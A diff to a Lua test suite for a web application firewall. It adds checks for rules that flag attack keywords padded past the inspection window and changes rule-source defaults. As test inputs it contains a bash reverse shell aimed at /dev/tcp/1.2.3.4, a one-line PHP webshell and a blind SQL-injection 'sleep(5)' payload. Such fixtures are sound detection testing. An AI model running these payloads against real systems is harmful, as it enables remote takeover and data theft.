@@ -34,6 +34,15 @@ local function check(cond, msg)
 end
 
 local SHIPPED_426 = waf.get_config().rule_upload_content_whole -- before set_only
+-- every rule ships at native; most of this file is about the other two
+do
+  local ships, sources = 0, waf.get_config().native_source
+  for id in pairs(sources) do
+    assert(sources[id] == "native", id .. " ships at native")
+    sources[id], ships = "shadow", ships + 1
+  end
+  assert(ships == 135, ships)
+end
 
 local SET = "0123456789ab"
 local LINE = "v=1 set=" .. SET .. " done=1 416:PHP_FILE;t=raw_head;o=0;past=0"
@@ -130,7 +139,7 @@ end
 local SHELL = "<?php system($_GET['c']);"
 local B = "WAF_PHP_WEBSHELL_BODY:BODY_IS_"
 local cfg = waf.get_config()
-check(cfg.native_source and cfg.native_source[416] == "shadow", "416 ships in shadow")
+check(cfg.native_source and cfg.native_source[416] == "shadow", "416 in shadow")
 
 waf._native_set_loaded(yes)
 local function parity_lines()
@@ -261,7 +270,7 @@ end
 
 -- ── Rule 402 in shadow ───────────────────────────────────────────────────────
 do
-  check(cfg.native_source[402] == "shadow", "402 ships in shadow")
+  check(cfg.native_source[402] == "shadow", "402 in shadow")
   set_only({ rule_upload_content = "block" })
   waf._native_set_loaded(function(set, _, id) return (set == SET and (id == 402 or id == 416)) and 1 or 0 end)
   ngx.now = function() return 9000 end
@@ -548,6 +557,72 @@ do
   waf._native_set_loaded(function(_, _, id) return id ~= 415 and 1 or 0 end)
   r, n = ask(NONE, form(PHP))
   check(r == W .. DEEP .. ":jpg" and n == 0 and C().not_loaded == 1, "415, engine 2")
+end
+
+-- ── Rules 427 and 428: an attack's words behind what the others read ─────────
+do
+  local shipped, logonly = require("cfm_waf_modes"), 0
+  for _, id in ipairs({ 427, 428 }) do if shipped[id].mode == "logonly" and not shipped[id].hold then logonly = logonly + 1 end end
+  check(logonly == 2, "427 and 428 ship logonly")
+  local function on(more)
+    local modes = { rule_padded_field = "logonly", rule_padded_body = "logonly" }
+    for _, k in ipairs(more or {}) do modes[k] = "logonly" end
+    set_only(modes)
+  end
+  -- the reasons of a POST of `line` behind done=1
+  local function ask(line, more)
+    local c = { uri = "/x", raw_uri = "/x", args = "", method = "POST", host = "t.example", ip = "192.0.2.1", cookie = "",
+      body = "a=1", headers = { ["content-type"] = "application/x-www-form-urlencoded", ["content-length"] = "3" } }
+    for k, v in pairs(more or {}) do c[k] = v end
+    ngx.var.cfm_waf_hits = "v=1 set=" .. SET .. " done=1" .. line
+    local _, _, _, action, hits = waf.check(c)
+    local out = {}
+    for _, h in ipairs(hits or {}) do out[#out + 1] = h.waf_rule_id .. " " .. h.reason .. " " .. h.action end
+    return table.concat(out, "; "), action
+  end
+  local was = { cfg.native_source[427], cfg.native_source[428] }
+  cfg.native_source[427], cfg.native_source[428] = "native", "native"
+  on()
+  local n = #logged
+  check(ask(" 427:SQL;t=field;k=q;o=40020;past=1") == "427 WAF_PADDED:SQL_PAST logonly", "427, past the window")
+  local ev = ""
+  for i = n + 1, #logged do if logged[i]:find("evidence rule=427", 1, true) then ev = logged[i] end end
+  check(ev:find('value="tag=SQL o=40020 part=q"', 1, true), "427: its evidence: " .. ev)
+  check(ask(" 428:LOOKUP;t=raw;o=40020;past=1") == "428 WAF_PADDED:LOOKUP_PAST logonly", "428, past the window")
+  for _, kind in ipairs({ "SHELL", "PERSIST", "FETCH", "MINER" }) do
+    check(ask(" 427:" .. kind .. ";t=field;k=q;o=4000;past=0") == "427 WAF_PADDED:" .. kind .. " logonly", kind .. " in the window: nobody else reads past 2 KB")
+  end
+  for _, kind in ipairs({ "SQL", "LOOKUP", "READ" }) do
+    check(ask(" 427:" .. kind .. ";t=field;k=q;o=4000;past=0") == "427 WAF_PADDED:" .. kind .. " logonly", kind .. " in the window: no rule that knows it has hit")
+  end
+  check(ask(" 427:SQL;t=field;k=q;o=4000;past=0 427:SHELL;t=field;k=q;o=40020;past=1") == "427 WAF_PADDED:SQL logonly", "the first of two")
+  -- a rule of the first 2 KB that hits says it
+  on({ "rule_reverse_shell" })
+  local r = ask(" 427:SHELL;t=field;k=q;o=20;past=0", { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
+  check(r:find("^322 ") and not r:find("427"), "322 has hit: " .. r)
+  r = ask(" 427:SHELL;t=field;k=q;o=20;past=0 427:MINER;t=field;k=q;o=40020;past=1", { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
+  check(r:find("^322 ") and r:find("427 WAF_PADDED:MINER_PAST", 1, true), "322 has hit, and past the window another word: " .. r)
+  on({ "rule_sqli_blind_lexical" })
+  r = ask(" 427:SQL;t=field;k=a;o=20;past=0", { body = "a=1) and sleep(5)" })
+  check(r:find("^309 ") and not r:find("427"), "309 has hit: " .. r)
+  r = ask(" 427:READ;t=field;k=a;o=20;past=0", { body = "a=1) and sleep(5)" })
+  check(r:find("^309 ") and r:find("427 WAF_PADDED:READ", 1, true), "309 knows another word: " .. r)
+  on()
+  -- no answer is no hit, and no Lua stands behind it
+  check(ask("") == "" and ask(" nr=427,428") == "", "clean, not reported")
+  local L = " 427:SQL;t=field;k=q;o=40020;past=1"
+  check(ask(L, { skip_rule_ids = { [427] = true } }) == "", "excluded")
+  check(ask(L, { critical_only = true }) == "", "critical_only")
+  check(ask(L, { method = "PUT" }) == "", "a POST alone")
+  cfg.native_source[427] = "lua"
+  check(ask(L) == "", "switched off by its source")
+  cfg.native_source[427] = "native"
+  waf.set_rule("rule_padded_field", "disabled")
+  check(ask(L) == "", "disabled")
+  waf.set_rule("rule_padded_field", "block")
+  local _, action = ask(L)
+  check(action == "block", "at block it blocks")
+  cfg.native_source[427], cfg.native_source[428] = was[1], was[2]
 end
 
 -- ── Rule 426: an uploaded file read whole ────────────────────────────────────
@@ -1447,7 +1522,8 @@ do
   }
   -- (the rules on a request: cfm_waf_native_request_test.lua)
   local request = require("cfm_waf_native_request").RULES
-  for id in pairs(cfg.native_source) do check(RULES[id] or request[id], id .. ": not in this table") end
+  local alone = { [427] = true, [428] = true } -- no twin
+  for id in pairs(cfg.native_source) do check(RULES[id] or request[id] or alone[id], id .. ": not in this table") end
   local every = waf._native_sample
   check(every == 64, "the sample is one in 64")
   waf._native_set_loaded(function(set) return set == SET and 1 or 0 end)
@@ -1581,11 +1657,11 @@ do
   end
   local src, lines = load({ [434] = "native", [402] = "lua" })
   check(src[434] == "native" and src[402] == "lua" and #lines == 0, "two rules set")
-  for id, was in pairs(cfg.native_source) do
-    check(id == 434 or id == 402 or src[id] == was, id .. " stays as shipped: " .. tostring(src[id]))
+  for id in pairs(cfg.native_source) do
+    check(id == 434 or id == 402 or src[id] == "native", id .. " stays as shipped: " .. tostring(src[id]))
   end
   src, lines = load({ [434] = "nativ", [311] = "native", ["402"] = "lua" })
-  check(src[434] == "shadow" and src[311] == nil and src["402"] == nil and src[402] == "shadow" and #lines == 3,
+  check(src[434] == "native" and src[311] == nil and src["402"] == nil and src[402] == "native" and #lines == 3,
     "a wrong word, a rule with no twin, a string key: " .. #lines)
   check(lines[1] and (lines[1] .. lines[2] .. lines[3]):find("native_source[string 402] = lua ignored", 1, true),
     "a string key says so: " .. tostring(lines[1]))
@@ -1595,7 +1671,7 @@ do
   check(src[104] == "native" and src[336] == "lua" and #lines == 0, "104 at native: " .. tostring(lines[1]))
   for _, v in ipairs({ "native", "shadow", true, 1 }) do
     src, lines = load(v)
-    check(type(src) == "table" and src[434] == "shadow" and #lines == 1, "native_source = " .. tostring(v) .. ": as shipped, logged")
+    check(type(src) == "table" and src[434] == "native" and #lines == 1, "native_source = " .. tostring(v) .. ": as shipped, logged")
   end
 
   -- another limit than the shipped one: the Lua decides, whatever the file says
@@ -1606,13 +1682,13 @@ do
       -- one on a request has limits of its own (cfm_waf_native_request.lua)
       src, lines = load({ [404] = "native", [434] = "native", [402] = "lua", [104] = "native" }, { [k] = v })
       check(src[404] == "shadow" and src[434] == "shadow" and src[402] == "lua" and src[104] == "native" and #lines == 1
-        and lines[1]:find("2 rule(s) at native kept in shadow, the Lua decides: " .. k .. " = " .. v, 1, true),
+        and lines[1]:find("16 rule(s) at native kept in shadow, the Lua decides: " .. k .. " = " .. v, 1, true),
         k .. " = " .. v .. ": " .. tostring(lines[1]))
     end
     src, lines = load({ [404] = "native" }, { [k] = tostring(shipped[k]) })
     check(src[404] == "native" and #lines == 0, k .. ", the shipped value as a string")
     src, lines = load({ [404] = "shadow" }, { [k] = shipped[k] * 4 })
-    check(src[404] == "shadow" and #lines == 0, k .. ", nothing at native: no line")
+    check(src[404] == "shadow" and #lines == 1 and lines[1]:find(" 16 rule(s) ", 1, true), k .. ", one in shadow already: " .. tostring(lines[1]))
   end
   -- a new length or score: a twin's goes into NATIVE_LIMITS, another's in `known`
   for k in pairs(shipped) do
